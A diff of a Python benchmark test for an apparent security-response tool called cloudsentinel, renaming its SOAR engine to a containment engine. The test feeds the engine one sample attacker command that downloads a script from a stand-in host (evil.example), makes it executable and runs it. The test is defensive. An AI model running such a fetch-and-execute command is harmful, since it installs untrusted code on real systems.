@@ -15,17 +15,17 @@ import time
 # MTTB must stay under 100ms
 
 def test_mttb_under_100ms(benchmark):
-    """SOAR processing must complete in under 100ms (target: 0.96ms median)."""
-    from cloudsentinel.soar import SOAREngine
+    """CONTAINMENT processing must complete in under 100ms (target: 0.96ms median)."""
+    from cloudsentinel.containment import CONTAINMENTEngine
 
-    soar = SOAREngine(
+    containment = CONTAINMENTEngine(
         risk_threshold=30,
         firewall_dry_run=True,
         mttb_target_ms=100,
     )
 
     async def _run():
-        await soar.process_event("bench_test", {
+        await containment.process_event("bench_test", {
             "eventid": "cloudsentinel.command.input",
             "input": "wget http://evil.example/bot.sh && chmod +x bot.sh && bash -c ./bot.sh",
             "src_ip": "8.8.8.8",
@@ -43,7 +43,7 @@ def test_mttb_under_100ms(benchmark):
     assert elapsed_ms < 100, f"MTTB {elapsed_ms:.2f}ms exceeds 100ms target"
 
 
-def test_soar_scoring_throughput(benchmark):
+def test_containment_scoring_throughput(benchmark):
     """Score 100 commands in under 1 second total."""
     from cloudsentinel.mitre import score_command
 
